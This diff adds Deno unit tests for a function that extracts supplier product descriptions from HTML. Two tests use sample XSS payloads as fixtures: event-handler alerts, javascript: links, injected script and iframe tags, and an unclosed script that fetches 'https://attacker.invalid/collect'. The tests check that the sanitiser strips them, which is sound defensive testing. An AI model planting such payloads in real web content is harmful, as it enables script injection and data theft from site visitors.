@@ -291,3 +291,74 @@ Deno.test("rejects Shopify storefront shell accidentally stored as product body 
   assert(isPageChromeDescription(polluted));
   assert(!isPageChromeDescription("<p>Organic All Blend Oil, 32 oz. Cold pressed oils.</p>"));
 });
+
+
+Deno.test("extracts product accordions inside nested product__accordion wrappers", () => {
+  const html = \`
+    <div class="product__accordion">
+      <details>
+        <summary>Product Details</summary>
+        <div class="accordion__content rte" id="nested-details">
+          <h3>Magnesium Complex</h3>
+          <p>Contains magnesium citrate and magnesium bisglycinate for daily nutritional support.</p>
+        </div>
+      </details>
+    </div>
+    <div class="footer-accordion"><details><summary>Shipping</summary><p>Footer only.</p></details></div>
+  \`;
+  const result = extractSupplierSections(html);
+  assert(result !== null);
+  assertStringIncludes(result, "Magnesium Complex");
+  assertStringIncludes(result, "magnesium citrate");
+  assert(!result.includes("Footer only"));
+});
+
+Deno.test("removes active content and strips all supplier-controlled attributes", () => {
+  const html = \`
+    <button aria-controls="details">Product Details</button>
+    <div id="details">
+      <h3 onclick="alert(1)">Vitamin D3</h3>
+      <p>Vitamin D3 supports normal immune system function and bone health.</p>
+      <a href="javascript:alert(1)" onmouseover="alert(2)">Supplier link</a>
+      <img src="https://attacker.invalid/x" onerror="alert(3)">
+      <script>window.__supplierInjected = true;</script>
+      <iframe src="https://attacker.invalid"></iframe>
+      <svg onload="alert(4)"><script>alert(5)</script></svg>
+      <style>body{display:none}</style>
+    </div>
+  \`;
+  const result = extractSupplierSections(html);
+  assert(result !== null);
+  assertStringIncludes(result, "Vitamin D3");
+  assertStringIncludes(result, "supports normal immune system function");
+  for (const unsafe of ["onclick", "onmouseover", "onerror", "onload", "javascript:", "attacker.invalid", "__supplierInjected", "display:none"]) {
+    assert(!result.includes(unsafe), "Unsafe supplier markup leaked: " + unsafe);
+  }
+});
+
+Deno.test("keeps safe product text before malformed unclosed script and discards the script tail", () => {
+  const html = \`
+    <button aria-controls="details">Product Details</button>
+    <div id="details">
+      <h3>Omega 3 Fish Oil</h3>
+      <p>Each serving provides essential omega three fatty acids for everyday nutritional support.</p>
+      <script>window.__injected = true; fetch("https://attacker.invalid/collect");
+    </div>
+  \`;
+  const result = extractSupplierSections(html);
+  assert(result !== null);
+  assertStringIncludes(result, "Omega 3 Fish Oil");
+  assert(!result.includes("__injected"));
+  assert(!result.includes("attacker.invalid"));
+});
+
+Deno.test("decodes decimal and hexadecimal HTML entities in supplier product text", () => {
+  const html = \`
+    <button aria-controls="details">Product Details</button>
+    <div id="details"><p>Vitamin C &#49;000 mg &amp; zinc &#x3C; daily serving details &#x3E;.</p>
+      <p>This product description contains enough useful information for the customer.</p></div>
+  \`;
+  const result = extractSupplierSections(html);
+  assert(result !== null);
+  assertStringIncludes(result, "Vitamin C 1000 mg & zinc < daily serving details >.");
+});
